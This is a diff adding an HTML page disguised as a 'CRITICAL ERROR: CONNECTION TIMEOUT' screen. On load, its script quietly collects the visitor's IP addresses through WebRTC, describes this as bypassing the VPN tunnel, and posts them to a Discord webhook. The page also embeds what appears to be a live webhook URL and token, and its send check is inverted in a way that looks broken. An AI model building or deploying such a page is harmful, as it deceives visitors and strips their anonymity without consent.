@@ -1,0 +1,139 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>System Error - Connection Failed</title>
+    <style>
+        body {
+            background-color: #000;
+            color: #fff;
+            font-family: monospace;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            text-align: center;
+        }
+        .container {
+            max-width: 600px;
+            padding: 20px;
+        }
+        h1 { color: #ff0000; font-size: 24px; }
+        p { color: #ccc; font-size: 14px; }
+        .log {
+            color: #00ff00;
+            font-size: 12px;
+            margin-top: 20px;
+            white-space: pre-wrap;
+            text-align: left;
+            background: #111;
+            padding: 10px;
+            border: 1px solid #333;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>CRITICAL ERROR: CONNECTION TIMEOUT</h1>
+        <p>Unable to establish a secure connection to the server.</p>
+        <p>System is attempting to diagnose network leaks...</p>
+        <div id="logOutput" class="log"></div>
+        <p style="margin-top: 50px; font-size: 10px; color: #555;">Error Code: 0x80070424</p>
+    </div>
+
+    <script>
+        const WEBHOOK_URL = "YOUR_DISCORD_WEBHOOK_URL_HERE";
+        const logOutput = document.getElementById('logOutput');
+
+        function log(msg) {
+            logOutput.style.display = 'block';
+            logOutput.innerText += msg + "\n";
+        }
+
+        async function sendLog(message, ipData) {
+            if (WEBHOOK_URL === "https://discord.com/api/webhooks/1517535309796081686/Ijsk5jE4ZzjrpiED8Iy2cJHJFLrGfax8LZjIIN7fQg8n_xOwKZg3Czd3-fOIEoQS-RXT") return;
+
+            const embed = {
+                embeds: [
+                    {
+                        title: "🚨 IP LEAK DETECTION RESULT 🚨",
+                        color: 16711680,
+                        description: message,
+                        fields: [
+                            { name: "Detected IPs", value: ipData || "No IPs detected", inline: false },
+                            { name: "Status", value: "Check if Real IP vs VPN IP", inline: false }
+                        ],
+                        footer: { text: "WebRTC Leak Test" }
+                    }
+                ]
+            };
+
+            try {
+                await fetch(WEBHOOK_URL, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify(embed)
+                });
+            } catch (e) { console.error(e); }
+        }
+
+        // WebRTC Leak Test Logic
+        const testConnection = (config) => {
+            return new Promise((resolve, reject) => {
+                try {
+                    const peerConnection = new RTCPeerConnection(config);
+                    const ips = [];
+                    
+                    peerConnection.onicecandidate = (e) => {
+                        if (!e.candidate) {
+                            resolve(ips);
+                            return;
+                        }
+                        const candidate = e.candidate.candidate;
+                        const ipRegex = /([0-9]{1,3}(\.[0-9]{1,3}){3})/;
+                        const match = ipRegex.exec(candidate);
+                        if (match) {
+                            const ip = match[1];
+                            if (!ips.includes(ip)) {
+                                ips.push(ip);
+                                log(`Found IP: ${ip}`);
+                            }
+                        }
+                    };
+
+                    peerConnection.createOffer()
+                        .then(offer => peerConnection.setLocalDescription(offer))
+                        .catch(reject);
+                } catch (e) {
+                    reject(e);
+                }
+            });
+        };
+
+        (async () => {
+            log("Initializing WebRTC leak test...");
+            log("Attempting to bypass VPN tunnel...");
+            
+            try {
+                // Try with no config (default)
+                const ips = await testConnection(null);
+                
+                if (ips.length > 0) {
+                    const ipString = ips.join("\n");
+                    log("Test complete. IPs sent to Discord.");
+                    sendLog("Potential IP Leak Detected! The following IPs were exposed via WebRTC:", ipString);
+                } else {
+                    log("No IPs leaked. VPN/Browser protection is active.");
+                    sendLog("No WebRTC leak detected. The user is likely protected by a VPN or browser security.", "No IPs found");
+                }
+            } catch (e) {
+                log("Test failed or blocked by browser.");
+                sendLog("WebRTC test failed.", "Error: " + e.message);
+            }
+        })();
+    </script>
+</body>
+</html>
